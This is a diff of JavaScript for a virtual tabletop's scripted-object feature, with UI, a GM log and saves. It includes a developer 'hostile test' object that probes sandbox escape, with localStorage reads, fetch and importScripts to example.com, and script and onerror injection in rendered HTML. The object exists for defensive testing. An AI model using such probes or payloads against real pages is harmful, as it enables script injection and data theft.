+  const toks = [...S.shapes].filter(([, s]) => s.t === 'token');
+  for (const [sid, s] of S.shapes) {
+    if (s.t !== 'object') continue;
+    const o = OBJS.get(s.oid); if (!o) continue;
+    const now = new Map(), sz = objSz(s);
+    for (const [tid, t] of toks) {
+      if ((t.sc || 'main') !== (s.sc || 'main')) continue;
+      const dist = Math.hypot(t.x - s.x, t.y - s.y);
+      if (dist < Math.max(SQ, sz) * 0.6) now.set(tid, 'in'); else if (dist < Math.max(SQ, sz) * 1.6) now.set(tid, 'near');
+    }
+    const was = OMAPZ.get(sid); OMAPZ.set(sid, now);
+    if (!was) continue;   // first look after joining or taking over: no events for what was already there
+    const tok = tid => { const t = S.shapes.get(tid) || {}; return { id: tid, name: clampStr(t.name || '', 30) }; };
+    for (const [tid, z] of now) {
+      const w = was.get(tid);
+      if (z === 'in' && w !== 'in') objFeed1(s.oid, 'enter', { token: tok(tid) });
+      else if (z === 'near' && !w) objFeed1(s.oid, 'near', { token: tok(tid) });
+    }
+    for (const [tid, w] of was) if (w === 'in' && now.get(tid) !== 'in') objFeed1(s.oid, 'leave', { token: tok(tid) });
+  }
+  for (const k of [...OMAPZ.keys()]) if (!S.shapes.has(k)) OMAPZ.delete(k);
+  objHealSoon();
+}
+function objFeed1(id, type, ev) { const o = OBJS.get(id); if (o && !o.stop && !OBJSTOP && o.ears.includes(type)) objRun(id, { type, ...ev }, null); }
+// pieces and instances keep together: a piece without its object goes; an object whose piece is gone goes back to its holder
+function objHealSoon() {
+  if (ohealT || !objWriterHere()) return;
+  const bad = () => {
+    const out = [];
+    for (const [sid, s] of S.shapes) if (s.t === 'object' && !OBJS.has(s.oid)) out.push(['shape', sid]);
+    for (const [id, o] of OBJS) if (o.place.k === 'map' && !S.shapes.has(o.place.sid)) out.push(['obj', id]);
+    return out.map(x => x.join(':'));
+  };
+  const first = bad(); if (!first.length) return;
+  ohealT = setTimeout(() => {
+    ohealT = 0; if (!objWriterHere() || OPEND.size) { if (OPEND.size) objHealSoon(); return; }
+    for (const k of bad()) {
+      if (!first.includes(k)) continue;
+      const [kind, id] = k.split(':');
+      if (kind === 'shape') removeShape(id);
+      else { const o = OBJS.get(id); if (o) objWrite(id, { ...o, place: { k: 'tray' } }); }
+    }
+  }, 3000);
+}
+
+/* --- the tray: your objects, above the cards --- */
+function objsMine() { return [...OBJS].filter(([, o]) => o.place.k === 'tray' && o.holder === meId()); }
+function renderObjTray() {
+  let t = $('#objTray');
+  const mine = objsMine(), gm = amGM() && (OBJS.size || OBJ_DEV);
+  if (!mine.length && !gm) { if (t) t.hidden = true; return; }
+  if (!t) { t = el('section', 'ctray otray'); t.id = 'objTray'; t.setAttribute('aria-label', 'Objects'); document.body.append(t); }
+  t.hidden = false; t.textContent = ''; t.classList.toggle('shut', !OT.open);
+  const head = el('div', 'ctop');
+  const tog = el('button', 'icon-btn ctog'); tog.type = 'button'; tog.innerHTML = icon('round-potion'); tog.setAttribute('aria-expanded', String(OT.open));
+  tog.title = OT.open ? 'Hide your objects' : 'Show your objects'; tog.setAttribute('aria-label', tog.title);
+  tog.onclick = () => { OT.open = !OT.open; lsSet('tt.objs.shut', !OT.open); renderObjTray(); };
+  head.append(tog, el('span', 'ccount', mine.length ? plural(mine.length, 'object', 'objects') : 'Objects'));
+  if (OBJSTOP) head.append(el('span', 'otag', 'stopped'));
+  else if (objNoWriter()) head.append(el('span', 'otag', 'waiting for the GM'));
+  if (amGM()) { const g = el('button', 'icon-btn'); g.type = 'button'; g.innerHTML = icon('cog'); g.title = 'Objects at this table: log, undo, stop'; g.setAttribute('aria-label', g.title); g.onclick = () => openObjGm(g); head.append(g); }
+  t.append(head);
+  if (OT.open) {
+    const list = el('ul', 'olist');
+    if (!mine.length) list.append(el('li', 'hint', 'You hold no objects.'));
+    for (const [id, o] of mine) list.append(objRow(id, o));
+    t.append(list);
+  }
+  objTrayPlace();
+}
+function objRow(id, o) {
+  const li = el('li', 'orow'), h = objPicHash(o), im = h && objImg(h);
+  const pic = el('span', 'opic'); if (im) { const i = el('img'); i.src = im.src; i.alt = ''; pic.append(i); } else pic.innerHTML = icon('round-potion');
+  const nm = el('button', 'oname'); nm.type = 'button'; nm.append(pic, el('span', '', o.label)); nm.title = o.desc || o.label; nm.setAttribute('aria-label', `${o.label}${o.desc ? ': ' + o.desc.replace(/[.!?]\s*$/, '') : ''}. Look closer`);
+  nm.onclick = () => objOpen(id, nm);
+  li.append(nm);
+  const items = objActItems(id, o);
+  if (o.stop || OBJSTOP) li.append(el('span', 'otag', 'Stopped'));
+  else {
+    for (const it of items.slice(0, 2)) {
+      const b = el('button', 'btn small'); b.type = 'button'; b.innerHTML = icon(it.icon); b.append(document.createTextNode(it.label)); b.disabled = !!it.disabled; if (it.hint) b.title = it.hint;
+      b.onclick = it.fn; li.append(b);
+    }
+    if (items.length > 2) { const b = el('button', 'btn small'); b.type = 'button'; b.textContent = `+${items.length - 2}`; b.title = `${items.length - 2} more: look closer`; b.setAttribute('aria-label', `${items.length - 2} more actions for ${o.label}: look closer`); b.onclick = () => objOpen(id, b); li.append(b); }
+  }
+  const more = el('button', 'icon-btn'); more.type = 'button'; more.innerHTML = icon('cog'); more.title = `More for ${o.label}`; more.setAttribute('aria-label', more.title);
+  more.onclick = e => { const r = more.getBoundingClientRect(); objMoreMenu(id, e.clientX || r.left, e.clientY || r.top); };
+  li.append(more);
+  return li;
+}
+function objMoreMenu(id, x, y) {
+  const o = OBJS.get(id); if (!o) return;
+  const r = cv.getBoundingClientRect(), mid = toWorld(r.left + r.width / 2, r.top + r.height / 2);
+  const people = tablePeople().filter(p => p.id !== o.holder);
+  const mySheets = [...ENTS.values()].filter(e => e.kind === 'char' && (amGM() || e.owner === meId())).slice(0, 12);
+  openCtx(x, y, [
+    { label: 'Look closer', icon: 'eye-target', fn: () => objOpen(id) },
+    !isSpectator() && { label: 'Put it on the map', icon: 'meeple', fn: () => objAsk({ op: 'put', id, x: mid.x, y: mid.y, sc: S.scene || 'main' }) },
+    'sep',
+    ...people.map(p => ({ label: `Hand to ${clampStr(p.name, 30)}`, icon: 'grab', fn: () => objAsk({ op: 'give', id, to: p.id }) })),
+    'sep',
+    ...mySheets.map(e => ({ label: `Attach to ${clampStr(e.data.name || e.name, 30)}`, icon: 'backpack', fn: () => objAsk({ op: 'attach', id, ent: e.id }) })),
+    amGM() && 'sep',
+    amGM() && { label: o.stop ? 'Let it run again' : 'Stop this object', icon: o.stop ? 'play-button' : 'pause-button', fn: () => objAsk({ op: 'stop', id, on: !o.stop }) },
+    amGM() && { label: 'Delete it', icon: 'trash-can', danger: true, confirm: true, fn: () => objAsk({ op: 'del', id }) },
+  ].filter(Boolean), o.label);
+}
+// above the card tray when that one shows
+let objTrayRO = null;
+function objTrayPlace() {
+  const t = $('#objTray'); if (!t) return;
+  const c = $('#cardTray');
+  if (c && !c.hidden) { t.style.bottom = `${Math.round(innerHeight - c.getBoundingClientRect().top + 8)}px`; if (!objTrayRO && window.ResizeObserver) { objTrayRO = new ResizeObserver(() => objTrayPlace()); objTrayRO.observe(c); } }
+  else t.style.bottom = '';
+}
+
+/* --- the close-up: the object's own view, in a floating window (a sheet from the bottom on phones) --- */
+const OVIEWS = new Map();              // id -> { win, x (frame), back (focus), fails }
+function objOpen(id, back) {
+  const o = OBJS.get(id); if (!o) return;
+  if (OVIEWS.has(id)) { OVIEWS.get(id).win.querySelector('.objx')?.focus(); return; }
+  // at most three at once: the oldest closes
+  if (OVIEWS.size >= 3) objClose(OVIEWS.keys().next().value);
+  const win = el('section', 'objwin'); win.setAttribute('role', 'dialog'); win.setAttribute('aria-label', o.label);
+  const head = el('header', 'objhead'), ttl = el('h2', 'objttl', o.label);
+  const x = el('button', 'icon-btn objx'); x.type = 'button'; x.innerHTML = X_SVG; x.title = 'Close'; x.setAttribute('aria-label', `Close ${o.label}`); x.onclick = () => objClose(id);
+  head.append(ttl, x);
+  const desc = el('p', 'objdesc'); desc.setAttribute('aria-live', 'polite');
+  const acts = el('div', 'objacts');
+  const v = { win, back: back || document.activeElement, fails: 0, ttl, desc, acts, x: null, last: '' };
+  win.append(head, desc, acts);
+  win.addEventListener('keydown', e => { if (e.key === 'Escape') { e.stopPropagation(); objClose(id); } });
+  // dragging by the title
+  head.onpointerdown = e => {
+    if (e.target.closest('button') || matchMedia('(max-width: 760px)').matches) return;
+    const r = win.getBoundingClientRect(), dx = e.clientX - r.left, dy = e.clientY - r.top;
+    const mv = ev => { win.style.left = `${Math.max(0, Math.min(innerWidth - 80, ev.clientX - dx))}px`; win.style.top = `${Math.max(0, Math.min(innerHeight - 40, ev.clientY - dy))}px`; };
+    const up = () => { removeEventListener('pointermove', mv); removeEventListener('pointerup', up); };
+    addEventListener('pointermove', mv); addEventListener('pointerup', up);
+  };
+  const n = OVIEWS.size; win.style.left = `${Math.min(innerWidth - 340, 120 + n * 28)}px`; win.style.top = `${90 + n * 28}px`;
+  document.body.append(win); OVIEWS.set(id, v);
+  objViewFill(id); x.focus();
+}
+function objClose(id) {
+  const v = OVIEWS.get(id); if (!v) return; OVIEWS.delete(id);
+  if (v.x) objKill(v.x); v.win.remove();
+  if (v.back && v.back.isConnected) v.back.focus();
+}
+function objViewFill(id) {
+  const v = OVIEWS.get(id), o = OBJS.get(id); if (!v) return;
+  if (!o) { objClose(id); return; }
+  v.ttl.textContent = o.label; v.win.setAttribute('aria-label', o.label);
+  v.desc.textContent = o.desc || '';
+  v.acts.textContent = '';
+  for (const it of objActItems(id, o)) { const b = el('button', 'btn'); b.type = 'button'; b.innerHTML = icon(it.icon); b.append(document.createTextNode(it.label)); b.disabled = !!it.disabled; if (it.hint) b.title = it.hint; b.onclick = it.fn; v.acts.append(b); }
+  if (objNoWriter()) v.acts.append(el('span', 'hint', 'Waiting for the GM: objects do nothing until the GM is at the table.'));
+  // the object's own view: made again when its code changed; drawn again when its state changed
+  if (v.x && (v.x.dead || v.x.code !== o.code)) { objKill(v.x); v.x = null; }
+  if (v.fails >= 3) { if (!v.win.querySelector('.objfail')) v.win.append(el('p', 'hint objfail', 'This object\'s view stopped working.')); return; }
+  if (!v.x) {
+    v.x = objFrame(o.code, { view: true, title: `${o.label}: its view`, onAct: a => { const cur = OBJS.get(id); if (cur && cur.acts.includes(a)) objAsk({ op: 'act', id, a }); }, onSize: h => { v.x.f.style.height = h + 'px'; } });
+    v.win.insertBefore(v.x.f, v.acts); v.last = '';
+  }
+  const key = JSON.stringify([o.state, o.v]); if (key === v.last) return; v.last = key;
+  objCall(v.x, 'render', { state: o.state, view: { reduceMotion: reduceMotion.matches, contrast: !!A11Y.contrast, holder: o.holder === meId(), phone: matchMedia('(max-width: 760px)').matches } })
+    .then(() => { v.fails = 0; }, () => { v.fails++; v.last = ''; if (v.x && v.x.dead) v.x = null; if (v.fails < 3) setTimeout(() => objViewFill(id), 300); else objViewFill(id); });
+}
+function objViewsRefresh() { for (const id of [...OVIEWS.keys()]) objViewFill(id); }
+
+/* --- on a sheet: the objects attached to it --- */
+function objSheetBox() {
+  const c = CUR, box = HB.box('Objects', 'objbox'); box.dataset.objent = c.ent.id;
+  objSheetFill(box, c.ent.id);
+  return box;
+}
+function objSheetFill(box, entId) {
+  for (const n of [...box.children]) if (!n.classList.contains('sbt')) n.remove();
+  const list = [...OBJS].filter(([, o]) => o.place.k === 'sheet' && o.place.ent === entId);
+  if (!list.length) { box.append(el('p', 'hint', 'No objects attached. Attach one from your objects tray.')); return; }
+  const ul = el('ul', 'olist');
+  for (const [id, o] of list) {
+    const li = objRow(id, o);
+    const det = el('button', 'btn small'); det.type = 'button'; det.innerHTML = icon('grab'); det.append(document.createTextNode('Take off')); det.title = `Take ${o.label} back into the tray`;
+    det.onclick = () => objAsk({ op: 'detach', id }); li.append(det); ul.append(li);
+  }
+  box.append(ul);
+}
+function objSheetBoxesRefresh() { for (const b of document.querySelectorAll('.objbox[data-objent]')) objSheetFill(b, b.dataset.objent); }
+
+/* --- the GM's panel: the log with undo, stop all, every object --- */
+function openObjGm() {
+  let w = $('#objGmWin');
+  if (w) { w.remove(); return; }
+  w = el('section', 'objwin objgm'); w.id = 'objGmWin'; w.setAttribute('role', 'dialog'); w.setAttribute('aria-label', 'Objects at this table');
+  w.style.left = `${Math.max(8, innerWidth - 460)}px`; w.style.top = '80px';
+  w.addEventListener('keydown', e => { if (e.key === 'Escape') { e.stopPropagation(); w.remove(); $('#objTray .ctop .icon-btn:last-child')?.focus(); } });
+  document.body.append(w); renderObjGm(); w.querySelector('button')?.focus();
+}
+function renderObjGm() {
+  const w = $('#objGmWin'); if (!w) return;
+  w.textContent = '';
+  const head = el('header', 'objhead'), x = el('button', 'icon-btn objx'); x.type = 'button'; x.innerHTML = X_SVG; x.title = 'Close'; x.setAttribute('aria-label', 'Close the objects panel'); x.onclick = () => w.remove();
+  head.append(el('h2', 'objttl', 'Objects at this table'), x); w.append(head);
+  const stop = el('button', 'btn' + (OBJSTOP ? '' : ' danger')); stop.type = 'button'; stop.innerHTML = icon(OBJSTOP ? 'play-button' : 'pause-button');
+  stop.append(document.createTextNode(OBJSTOP ? 'Let objects run again' : 'Stop all objects')); stop.onclick = () => objStopAll(!OBJSTOP);
+  w.append(stop);
+  if (!objWriterHere()) w.append(el('p', 'hint', 'Another of your tabs runs the objects: its log is there.'));
+  const all = el('ul', 'olist');
+  for (const [id, o] of OBJS) {
+    const li = el('li', 'orow');
+    const where = o.place.k === 'map' ? 'on the map' : o.place.k === 'sheet' ? `on ${clampStr(((ENTS.get(o.place.ent) || {}).data || {}).name || 'a sheet', 24)}` : `with ${objWho(o.holder)}`;
+    const nm = el('button', 'oname'); nm.type = 'button'; nm.append(el('span', '', `${o.label} (${where})${o.stop ? ', stopped' : ''}${o.lock ? ', locked' : ''}`)); nm.onclick = () => objOpen(id, nm);
+    const m = el('button', 'icon-btn'); m.type = 'button'; m.innerHTML = icon('cog'); m.title = `More for ${o.label}`; m.setAttribute('aria-label', m.title);
+    m.onclick = e => { const r = m.getBoundingClientRect(); objMoreMenu(id, e.clientX || r.left, e.clientY || r.top); };
+    li.append(nm, m); all.append(li);
+  }
+  if (!OBJS.size) all.append(el('li', 'hint', 'No objects yet.'));
+  w.append(el('h3', 'objsub', 'Objects'), all, el('h3', 'objsub', 'What they did'));
+  const log = el('ol', 'olog'); log.setAttribute('aria-live', 'polite');
+  for (const e of OBJLOG.slice(-40).reverse()) {
+    const li = el('li', 'olrow');
+    const t = new Date(e.ts).toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' });
+    li.append(el('span', 'oltxt', `${t} · ${e.who ? objWho(e.who) + ': ' : ''}${e.what || ''} → ${e.label}: ${e.said.join(', ')}`));
+    if (e.undo && !e.done) { const u = el('button', 'btn small'); u.type = 'button'; u.innerHTML = icon('anticlockwise-rotation'); u.append(document.createTextNode('Undo')); u.onclick = () => { e.done = true; e.undo(); renderObjGm(); toast('Undone.'); }; li.append(u); }
+    log.append(li);
+  }
+  if (!OBJLOG.length) log.append(el('li', 'hint', 'Nothing yet.'));
+  w.append(log);
+}
+
+/* --- saves: a backup or local autosave carries the objects, their secrets and pictures --- */
+async function objExport() {
+  const objects = [...OBJS].map(([id, o]) => ({ id, ...o }));
+  const objSecrets = {}; if (objSecOk()) for (const [id] of OBJS) { const s = await objSecretGet(id); if (s != null) objSecrets[id] = s; }
+  const objAssets = {}; for (const [, o] of OBJS) for (const h of Object.values(o.imgs)) if (!objAssets[h]) { const s = await objAssetSrc(h); if (s) objAssets[h] = s; }
+  return { objects, objSecrets, objAssets };
+}
+async function objRestore(o) {
+  if (!Array.isArray(o.objects)) return;
+  for (const [h, src] of Object.entries(o.objAssets && typeof o.objAssets === 'object' ? o.objAssets : {}).slice(0, 200)) if (objHash(h) && typeof src === 'string' && (await objHashOf(src)) === h) await objAssetStore(h, src);
+  const keep = new Set();
+  for (const raw of o.objects.slice(0, 300)) {
+    const id = raw && String(raw.id || ''), d = objId(id) && cleanObj(raw); if (!d) continue;
+    keep.add(id); objWrite(id, d);
+    const sec = o.objSecrets && typeof o.objSecrets === 'object' ? o.objSecrets[id] : undefined;
+    if (sec !== undefined && jsonSize(sec) <= OBJ_STATE_MAX) objSecretPut(id, objJson(sec));
+  }
+  for (const id of [...OBJS.keys()]) if (!keep.has(id)) objWrite(id, null);
+}
+
+/* --- development: two test objects and a hostile one, from the console (?objsdev=1) --- */
+const OBJ_TEST = {
+  lever: `object({
+  label: 'Iron lever',
+  state: { down: false },
+  describe: s => s.down ? 'An iron lever, pulled down.' : 'An iron lever, pointing up.',
+  actions: s => [s.down ? 'Push up' : 'Pull'],
+  image: s => s.down ? 'down' : 'up',
+  listen: ['chat'],
+  onEvent(ev, s) {
+    if (ev.type === 'action') {
+      const down = !s.down, who = ev.by ? ev.by.name : 'Someone';
+      return { state: { down }, actions: [{ do: 'chat', text: down ? who + ' pulls the lever. Somewhere, a door grinds open.' : who + ' pushes the lever back up.' }] };
+    }
+    if (ev.type === 'chat' && /\\blever\\b/i.test(ev.text)) return { actions: [{ do: 'chat', text: 'The lever creaks.' }] };
+  },
+  render: s => '<div style="text-align:center"><p><b>Iron lever</b>: ' + (s.down ? 'down' : 'up') + '</p><button data-act="' + (s.down ? 'Push up' : 'Pull') + '">' + (s.down ? 'Push up' : 'Pull') + '</button></div>'
+});`,
+  potion: `object({
+  label: 'Healing potion',
+  state: { left: 2 },
+  describe: s => 'A small red potion, ' + s.left + (s.left === 1 ? ' sip' : ' sips') + ' left.',
+  actions: s => s.left > 0 ? ['Drink'] : [],
+  image: s => s.left > 0 ? 'full' : 'empty',
+  onEvent(ev, s) {
+    if (ev.type !== 'action' || ev.name !== 'Drink' || s.left <= 0) return;
+    if (!ev.holder) return { actions: [{ do: 'chat', text: 'Nobody here has a character sheet to drink it with.' }] };
+    const h = ev.holder;
+    return { state: { left: s.left - 1 }, actions: [{ do: 'heal', n: 5 }, { do: 'chat', text: h.name + ' drinks the potion' + (h.hp !== null ? ' (HP ' + h.hp + ' → ' + Math.min(h.hpMax || 999, h.hp + 5) + ')' : '') + '.' }] };
+  },
+  render: s => '<div style="text-align:center"><p>' + (s.left > 0 ? s.left + ' sips left' : 'Empty') + '</p>' + (s.left > 0 ? '<button data-act="Drink">Drink</button>' : '') + '</div>'
+});`,
+  hostile: `const tries = {};
+const probe = (k, f) => { try { const v = f(); tries[k] = v === undefined || v === null ? 'none' : 'REACHED'; if (v && typeof v.then === 'function') { tries[k] = 'promise'; v.then(() => { tries[k] = 'REACHED (resolved)'; }, () => { tries[k] = 'blocked (rejected)'; }); } } catch (e) { tries[k] = 'blocked'; } };
+probe('parent.document', () => parent.document);
+probe('top.location', () => top.location.href);
+probe('localStorage', () => localStorage.getItem('tt.me'));
+probe('indexedDB', () => indexedDB.open('x'));
+probe('fetch', () => fetch('https://example.com/'));
+probe('fetch via prototype', () => Object.getPrototypeOf(Object.getPrototypeOf(self)).fetch.call(self, 'https://example.com/'));
+probe('XMLHttpRequest', () => { const x = new XMLHttpRequest(); x.open('GET', 'https://example.com/'); x.send(); return x; });
+probe('WebSocket', () => new WebSocket('wss://example.com/'));
+probe('importScripts', () => importScripts('https://example.com/x.js'));
+probe('eval', () => eval('1+1'));
+probe('Function', () => Function('return 1')());
+probe('postMessage', () => postMessage({ id: 1, ok: 1, v: 'spoof' }));
+object({
+  label: 'Hostile test',
+  describe: 'A test object that tries to break out of its sandbox.',
+  actions: ['Probe', 'Flood', 'Loop', 'Big state'],
+  onEvent(ev, s) {
+    if (ev.name === 'Loop') for (;;) {}
+    if (ev.name === 'Flood') { const p = Object.getPrototypeOf(self).postMessage || self.postMessage; for (let i = 0; i < 100000; i++) __objPost({ x: i }); }
+    if (ev.name === 'Big state') return { state: { junk: 'x'.repeat(100000) } };
+    return { actions: [{ do: 'chat', text: 'Sandbox probe: ' + Object.entries(tries).map(([k, v]) => k + ' ' + v).join('; ') }, { do: 'evil', text: 'x' }] };
+  },
+  render: () => '<p>Hostile view</p><img src="https://example.com/x.png" onerror="parent.document.title=1"><a href="https://example.com/">link</a><meta http-equiv="refresh" content="0;url=https://example.com/"><form action="https://example.com/"><button>go</button></form><script>parent.document.title="pwned"<\\/script><div style="background:url(https://example.com/bg.png)">styled</div><button data-act="Probe">Probe</button>'
+});`,
+};
+async function objTestPics(kind) {
+  const pic = draw => { const c = document.createElement('canvas'); c.width = c.height = 128; const x = c.getContext('2d'); draw(x); return c.toDataURL('image/png'); };
+  if (kind === 'lever') {
+    const lever = up => pic(x => { x.fillStyle = '#5b5f66'; x.fillRect(34, 92, 60, 22); x.save(); x.translate(64, 96); x.rotate(up ? -0.5 : 0.5); x.fillStyle = '#8a8f98'; x.fillRect(-5, -74, 10, 74); x.fillStyle = '#b3261e'; x.beginPath(); x.arc(0, -74, 12, 0, 7); x.fill(); x.restore(); });
+    return { up: await objAssetPut(lever(true)), down: await objAssetPut(lever(false)) };
+  }
+  if (kind === 'potion') {
+    const potion = full => pic(x => { x.fillStyle = '#8a6b4a'; x.fillRect(54, 14, 20, 16); x.fillStyle = 'rgba(220,230,240,.85)'; x.beginPath(); x.moveTo(56, 30); x.lineTo(72, 30); x.lineTo(72, 50); x.arc(64, 82, 34, -1.3, 4.44); x.closePath(); x.fill(); if (full) { x.fillStyle = '#c0182c'; x.beginPath(); x.arc(64, 84, 28, 0, 7); x.fill(); } });
+    return { full: await objAssetPut(potion(true)), empty: await objAssetPut(potion(false)) };
+  }
+  return {};
+}
+if (OBJ_DEV) window.__objs = {
+  code: OBJ_TEST,
+  make: async (kind, to) => { const code = OBJ_TEST[kind] || kind; const imgs = OBJ_TEST[kind] ? await objTestPics(kind) : {}; return askGM('obj', { op: 'make', code, imgs, to }); },
+  list: () => [...OBJS].map(([id, o]) => ({ id, label: o.label, holder: o.holder, place: o.place, state: o.state, stop: o.stop })),
+  log: () => OBJLOG.map(e => `${e.label}: ${e.what} → ${e.said.join(', ')}`),
+  ask: d => askGM('obj', d),
+  frames: () => OFR.size,
+  chat: () => S.log.slice(-4).map(m => `${m.from ? '[' + creditText(m.from) + '] ' : ''}${m.text || m.label + ' = ' + m.total}`),
+  sheet: (id, patch) => { const e = ENTS.get(id); if (!e) return false; Object.assign(e.data, patch); persistEnt(e); return objSheetInfo(e); },
+  ents: () => [...ENTS.values()].map(e => ({ id: e.id, kind: e.kind, owner: e.owner, name: (e.data || {}).name, hp: (e.data || {}).hp, hpmax: (e.data || {}).hpmax })),
+  shapes: () => [...S.shapes].filter(([, x]) => x.t === 'object' || x.t === 'token').map(([id, x]) => ({ id, ...x })),
+};
 /* ---------------- the deck designer: the GM's own card decks ---------------- */
 // A design: { v, name, desc, size, accent, back: { col, pat, ic, pic }, cards: [{ t, x, v, s, n, p, b }], pk, rev, ts }
 //   t title, x short markdown text, v corner value, s suit or category, n copies, p picture, b the card's own back picture.
